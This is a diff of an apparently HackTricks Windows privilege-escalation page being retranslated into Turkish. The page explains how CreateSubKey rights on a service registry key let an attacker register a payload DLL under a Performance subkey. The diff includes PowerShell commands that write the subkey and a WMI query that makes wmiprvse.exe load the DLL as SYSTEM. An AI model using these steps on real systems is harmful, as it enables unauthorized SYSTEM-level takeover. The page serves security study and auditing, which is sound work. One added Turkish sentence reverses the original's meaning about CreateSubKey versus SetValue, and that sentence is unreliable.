@@ -1,71 +1,78 @@
-# AppendData/AddSubdirectory Permission over Service Registry
+# <span class="translation-source-anchor" id="appenddataaddsubdirectory-permission-over-service-registry"></span>Service Registry'de AppendData/AddSubdirectory İzni
 
 {{#include ../../banners/hacktricks-training.md}}
 
 **Orijinal gönderi:** [**https://itm4n.github.io/windows-registry-rpceptmapper-eop/**](https://itm4n.github.io/windows-registry-rpceptmapper-eop/)<sup>[[3]](#references)</sup>
 
-## Özet
+## <span class="translation-source-anchor" id="summary"></span>Özet
 
-Bir service registry key üzerinde yalnızca **`Create Subkey`** / **`AppendData/AddSubdirectory`** izinlerine sahipseniz, bu yine de iyi bir privesc fırsatıdır. Genellikle **`ImagePath`**, **`ServiceDll`** veya mevcut diğer değerlerin üzerine doğrudan yazamazsınız; ancak yine de aşağıdaki konumların altında bir **`Performance`** alt anahtarı oluşturabilirsiniz:
+Bir hizmet kayıt defteri anahtarında yalnızca **`Create Subkey`** / **`AppendData/AddSubdirectory`** izniniz varsa bu yine de ayrıcalık yükseltme için iyi bir ipucudur. Genellikle **`ImagePath`, `ServiceDll` veya mevcut diğer değerlerin üzerine doğrudan yazamazsınız** ; ancak yine de aşağıdaki konumlarda bir **`Performance`** alt anahtarı oluşturabilirsiniz:
 
 - **`HKLM\SYSTEM\CurrentControlSet\Services\RpcEptMapper`**
 - **`HKLM\SYSTEM\CurrentControlSet\Services\Dnscache`**
-- Token'ınızın **`KEY_CREATE_SUB_KEY`** yetkisine sahip olduğu diğer tüm **`HKLM\SYSTEM\CurrentControlSet\Services\<service>`** anahtarları
+- Belirtecinizin **`HKLM\SYSTEM\CurrentControlSet\Services\<service>`** **`KEY_CREATE_SUB_KEY`** iznine sahip olduğu diğer tüm anahtarlar
 
-Buradaki püf noktası, Windows'un eski **PerfLib V1** registration modelini hâlâ desteklemesidir. Bir service'in **`Performance`** alt anahtarı varsa Windows, bir performance counter consumer veri istediğinde buradaki bir DLL'yi yükleyebilir.
+İşin püf noktası, Windows'un eski **PerfLib V1** kayıt modelini hâlâ desteklemesidir. Bir hizmetin **`Performance`** alt anahtarı varsa Windows, bir performans sayacı veri istediğinde buradan bir DLL yükleyebilir.
 
-Microsoft documentation'a göre minimum registration şöyledir:<sup>[[1]](#references)</sup>
+Microsoft belgelerine göre asgari kayıt şu şekildedir:<sup>[[1]](#references)</sup>
+
 ```text
 HKLM\SYSTEM\CurrentControlSet\Services\<service>\Performance
-Library = C:\Path\payload.dll
-Open    = OpenPerfData
-Collect = CollectPerfData
-Close   = ClosePerfData
+  Library = C:\Path\payload.dll
+  Open    = OpenPerfData
+  Collect = CollectPerfData
+  Close   = ClosePerfData
 ```
-Dolayısıyla offensive çıkarım şudur: **yalnızca `SetValue` yerine `CreateSubKey` elde ettiğiniz için bir service registry bulgusunu göz ardı etmeyin**.<sup>[[3]](#references)</sup>
 
-## Bunun code execution için yeterli olmasının nedeni
+Buradan çıkarılacak saldırı odaklı sonuç şu: **`CreateSubKey` yerine yalnızca `SetValue` izniniz var diye bir hizmet kayıt defteri bulgusunu göz ardı etmeyin**.<sup>[[3]](#references)</sup>
 
-`Performance` subkey'i bu servislerde genellikle varsayılan olarak mevcut değildir; bu nedenle ihtiyacınız olan primitive **`KEY_CREATE_SUB_KEY`**'dir. Key oluşturulduğunda ve `Library`/`Open`/`Collect`/`Close` içerdiğinde, herhangi bir **performance counter consumer** DLL yüklemesini tetikleyebilir.<sup>[[3]](#references)</sup>
+## <span class="translation-source-anchor" id="why-this-is-enough-for-code-execution"></span>Kod yürütmek için bunun neden yeterli olduğu
 
-Birkaç önemli ayrıntı:
+Bu hizmetlerde varsayılan olarak `Performance` alt anahtarı genellikle **bulunmaz** ; dolayısıyla ihtiyacınız olan temel izin **`KEY_CREATE_SUB_KEY`** iznidir. Anahtar oluşturulup içinde `Library`/`Open`/`Collect`/`Close` değerleri yer aldığında, herhangi bir **performans sayacı tüketicisi** DLL'nin yüklenmesini tetikleyebilir.<sup>[[3]](#references)</sup>
 
-- **`Library`** value'su bir **full DLL path** gösterebilir.
-- DLL, **`OpenPerfData`**, **`CollectPerfData`** ve **`ClosePerfData`** export'larını sunmalı ve `ERROR_SUCCESS` döndürmelidir.
-- Code, **vulnerable service process**'inde değil, **consumer'ın context**'inde çalışır.
-- Klasik `RpcEptMapper` / `Dnscache` örneğinde bir **WMI performance query**, **`wmiprvse.exe`**'nin DLL'yi **`NT AUTHORITY\SYSTEM`** olarak yüklemesini sağlayabilir.
+Dikkat edilmesi gereken birkaç ayrıntı:
 
-Primitive'in triage sırasında gözden kaçmasının nedeni budur: parent service key "fully writable" değildir, ancak yine de weaponize edilebilir.
+- **`Library`** değeri bir **tam DLL yolunu** gösterebilir.
+- DLL, **`OpenPerfData`**, **`CollectPerfData`** ve **`ClosePerfData`** işlevlerini dışa aktarmalı ve `ERROR_SUCCESS` döndürmelidir.
+- Kod, **tüketicinin bağlamında** çalışır; **bu, mutlaka savunmasız hizmet sürecinde çalıştığı anlamına gelmez**.
+- Klasik `RpcEptMapper` / `Dnscache` örneğinde, bir **WMI performans sorgusu** **`wmiprvse.exe`** sürecinin DLL'yi **`NT AUTHORITY\SYSTEM`** olarak yüklemesini sağlayabilir.
 
-## Quick enumeration
+Bu nedenle bu izin gözden geçirme sırasında kolayca gözden kaçabilir: üst hizmet anahtarı "tam yazılabilir" değildir, ancak yine de istismar edilebilir.
 
-**AccessChk** ile manual spot-check:
+## <span class="translation-source-anchor" id="quick-enumeration"></span>Hızlı numaralandırma
+
+**AccessChk** ile elle kontrol:
+
 ```bash
 accesschk.exe -k -w hklm\system\currentcontrolset\services\rpceptmapper
 accesschk.exe -k -w hklm\system\currentcontrolset\services\dnscache
 ```
-Hizmet anahtarlarında **`CreateSubKey`** yetkisine sahip düşük ayrıcalıklı principal'ları aramak için PowerShell örneği:
+
+Hizmet anahtarlarında **`CreateSubKey`** iznine sahip düşük ayrıcalıklı sorumluları aramak için PowerShell örneği:
+
 ```powershell
 Get-ChildItem HKLM:\SYSTEM\CurrentControlSet\Services | ForEach-Object {
-$weak = (Get-Acl $_.PSPath).Access | Where-Object {
-$_.AccessControlType -eq 'Allow' -and
-($_.RegistryRights -band [System.Security.AccessControl.RegistryRights]::CreateSubKey) -eq [System.Security.AccessControl.RegistryRights]::CreateSubKey -and
-$_.IdentityReference -match 'Users|Authenticated Users|INTERACTIVE|Network Configuration Operators'
-}
-if ($weak) {
-[pscustomobject]@{Service=$_.PSChildName; Principals=($weak.IdentityReference -join ', '); Rights=($weak.RegistryRights -join '; ')}
-}
+  $weak = (Get-Acl $_.PSPath).Access | Where-Object {
+    $_.AccessControlType -eq 'Allow' -and
+    ($_.RegistryRights -band [System.Security.AccessControl.RegistryRights]::CreateSubKey) -eq [System.Security.AccessControl.RegistryRights]::CreateSubKey -and
+    $_.IdentityReference -match 'Users|Authenticated Users|INTERACTIVE|Network Configuration Operators'
+  }
+  if ($weak) {
+    [pscustomobject]@{Service=$_.PSChildName; Principals=($weak.IdentityReference -join ', '); Rights=($weak.RegistryRights -join '; ')}
+  }
 }
 ```
-Faydalı araçlar:
 
-- **PrivescCheck**: `Get-ModifiableRegistryPath`, bu tür sorunları tespit etmek için özel olarak oluşturulmuştur.<sup>[[3]](#references)</sup>
+Yararlı araçlar:
+
+- **PrivescCheck**: `Get-ModifiableRegistryPath`, özellikle bu tür sorunları tespit etmek için oluşturulmuştur.<sup>[[3]](#references)</sup>
 - **SharpUp**: `SharpUp.exe audit ModifiableServiceRegistryKeys`
-- **Perfusion**: Eski ve savunmasız hedeflerde DLL bırakma, `Performance` kaydı oluşturma, WMI trigger'ı, token duplication ve temizleme işlemlerini otomatikleştirir (örneğin: `Perfusion.exe -c cmd -i -k Dnscache`).<sup>[[4]](#references)</sup>
+- **Perfusion**: Eski, savunmasız hedeflerde DLL bırakma, `Performance` kaydı oluşturma, WMI tetikleyicisi, belirteç çoğaltma ve temizleme işlemlerini otomatikleştirir (örneğin: `Perfusion.exe -c cmd -i -k Dnscache`).<sup>[[4]](#references)</sup>
 
-## İstismar akışı
+## <span class="translation-source-anchor" id="abuse-flow"></span>Kötüye kullanım akışı
 
-`Performance` subkey'ini oluşturun ve gerekli değerleri ekleyin:<sup>[[3]](#references)</sup>
+`Performance` alt anahtarını oluşturun ve gerekli değerleri ekleyin:<sup>[[3]](#references)</sup>
+
 ```powershell
 $svc = 'RpcEptMapper' # or Dnscache / NetBT / another vulnerable service
 $k = "HKLM:\SYSTEM\CurrentControlSet\Services\$svc\Performance"
@@ -75,35 +82,38 @@ New-ItemProperty $k -Name Open -Value 'OpenPerfData' -PropertyType String -Force
 New-ItemProperty $k -Name Collect -Value 'CollectPerfData' -PropertyType String -Force | Out-Null
 New-ItemProperty $k -Name Close -Value 'ClosePerfData' -PropertyType String -Force | Out-Null
 ```
-Ardından **privileged** bir performans consumer'ını tetikleyin. Klasik bir örnek, `Win32_Perf*` sınıfları üzerinden yapılan bir WMI sorgusudur:<sup>[[3]](#references)</sup>
+
+Ardından **yükseltilmiş ayrıcalıklara sahip** bir performans tüketicisini tetikleyin. Klasik bir örnek, `Win32_Perf*` sınıfları üzerinden yapılan bir WMI sorgusudur:<sup>[[3]](#references)</sup>
+
 ```powershell
 powershell.exe -NoProfile -Command "Get-WmiObject -List | Where-Object { $_.Name -like 'Win32_Perf*' } | Out-Null"
 ```
-Operasyonel notlar:
 
-- **`perfmon.exe`** başlatmak, counter registration işleminin doğru olduğunu doğrulamak için kullanışlıdır; ancak bu genellikle DLL'i yalnızca **kendi kullanıcı context'inizde** yükler.
-- Gerçek bir LPE için **WMI** gibi **privileged** bir consumer'ı tetikleyin.
-- Kendi exploit'inizi yazıyorsanız, DLL içinden doğrudan `cmd.exe` başlatmak genellikle sizi **session 0** içinde bir shell ile bırakır. `Perfusion`, privileged token'ı saldırganın session'ında suspended olarak oluşturulmuş bir process'e duplicate ederek bunu çözer.<sup>[[4]](#references)</sup>
-- DLL architecture'ını hedef consumer ile eşleştirin (**x64 sistemlerde x64**).
+İşleyişe ilişkin notlar:
 
-## Version notes / recent developments
+- **`perfmon.exe`** işlemini başlatmak, sayaç kaydının doğru olduğunu doğrulamak için yararlıdır; ancak bu genellikle DLL'yi yalnızca **kendi kullanıcı bağlamınızda** yükler.
+- Gerçek bir LPE için **yükseltilmiş ayrıcalıklara sahip** bir tüketiciyi (örneğin **WMI**) tetikleyin.
+- Kendi istismarınızı yazıyorsanız, `cmd.exe` dosyasını doğrudan DLL içinden başlatmak genellikle size **0. oturumda** bir kabuk verir. `Perfusion`, ayrıcalıklı belirteci saldırganın oturumunda askıya alınmış olarak oluşturulan bir işleme çoğaltarak bu sorunu çözer.<sup>[[4]](#references)</sup>
+- DLL mimarisini hedef tüketiciyle eşleştirin (**x64 sistemlerde x64**).
 
-Tarihsel olarak built-in weak key'ler şunlardı:<sup>[[4]](#references)</sup>
+## <span class="translation-source-anchor" id="version-notes--recent-developments"></span>Sürüm notları / son gelişmeler
+
+Geçmişte yerleşik zayıf anahtarlar şunlardı:<sup>[[4]](#references)</sup>
 
 - **Windows 7 / Windows Server 2008 R2**: `RpcEptMapper` ve `Dnscache`
-- **Windows 8 / Windows Server 2012**: `RpcEptMapper`
+- **Windows 8 / Windows Sunucusu 2012**: `RpcEptMapper`
 
-`Perfusion`, **Nisan 2021** güncellemelerinin güncellenmiş **Windows 8 / Windows Server 2012** sistemlerde kolay exploitation path'ini kaldırdığını, **Windows 7 / Windows Server 2008 R2** sistemlerin ise **`Dnscache`** üzerinden exploitable olmaya devam ettiğini belirtiyor.<sup>[[4]](#references)</sup>
+`Perfusion`, **Nisan 2021** güncellemelerinin güncellenmiş **Windows 8 / Windows Server 2012** sistemlerindeki kolay istismar yolunu kapattığını belirtiyor; oysa **Windows 7 / Windows Server 2008 R2** , **`Dnscache`** üzerinden istismar edilebilir durumda kaldı.<sup>[[4]](#references)</sup>
 
-Bu primitive **yalnızca tarihsel** değildir. **Ocak 2025'te** Microsoft, **`Network Configuration Operators`** üyelerinin **`Dnscache`** ve **`NetBT`** altında subkey'ler oluşturabildiği ilişkili bir AD DS issue'sunu patch'ledi ve aynı **Performance-counter DLL registration** fikri, desteklenen sistemlerde **SYSTEM**'e ulaşmak için yeniden kullanılabildi.<sup>[[2]](#references)</sup>
+Bu yöntem **yalnızca geçmişte kalmış bir şey** değildir. **Ocak 2025'te** Microsoft, **`Network Configuration Operators`** üyelerinin **`Dnscache`** ve **`NetBT`** altında alt anahtarlar oluşturmasına olanak tanıyan, AD DS ile ilgili benzer bir sorunu yamaladı; aynı **performans sayacı DLL'si kaydı** fikri, desteklenen sistemlerde **SYSTEM** yetkisine ulaşmak için yeniden kullanılabilirdi.<sup>[[2]](#references)</sup>
 
-Dolayısıyla modern ders geneldir: düşük yetkili bir principal'ın **`HKLM\SYSTEM\CurrentControlSet\Services\<service>`** üzerinde **`CreateSubKey`** yetkisi olduğu her durumda, bulguyu göz ardı etmeden önce bir **`Performance`** child key'inin yeterli olup olmadığını kontrol edin.
+Dolayısıyla günümüz için çıkarılacak ders genel niteliktedir: düşük ayrıcalıklı bir sorumlunun **`CreateSubKey`** izni **`HKLM\SYSTEM\CurrentControlSet\Services\<service>`** üzerinde varsa, bulguyu göz ardı etmeden önce **`Performance`** alt anahtarının yeterli olup olmadığını kontrol edin.
 
 ## <span class="translation-source-anchor" id="references"></span>Kaynaklar
 
-- [1] [Microsoft Learn - Creating the Application's Performance Key](https://learn.microsoft.com/en-us/windows/win32/perfctrs/creating-the-applications-performance-key)
-- [2] [BirkeP - Active Directory Domain Services Elevation of Privilege Vulnerability (CVE-2025-21293)](https://birkep.github.io/posts/Windows-LPE/)
-- [3] [itm4n - Windows RpcEptMapper Service Insecure Registry Permissions EoP](https://itm4n.github.io/windows-registry-rpceptmapper-eop/)
-- [4] [itm4n - Perfusion (exploit for the RpcEptMapper registry key permissions vulnerability)](https://github.com/itm4n/Perfusion)
+- [1] [Microsoft Learn - Uygulamanın Performance Anahtarını Oluşturma](https://learn.microsoft.com/en-us/windows/win32/perfctrs/creating-the-applications-performance-key)
+- [2] [BirkeP - Active Directory Etki Alanı Hizmetlerinde Ayrıcalık Yükseltme Güvenlik Açığı (CVE-2025-21293)](https://birkep.github.io/posts/Windows-LPE/)
+- [3] [itm4n - Windows RpcEptMapper Hizmetindeki Güvenli Olmayan Kayıt Defteri İzinleriyle Ayrıcalık Yükseltme](https://itm4n.github.io/windows-registry-rpceptmapper-eop/)
+- [4] [itm4n - Perfusion (RpcEptMapper kayıt defteri anahtarı izinleri güvenlik açığı için istismar aracı)](https://github.com/itm4n/Perfusion)
 
 {{#include ../../banners/hacktricks-training.md}}
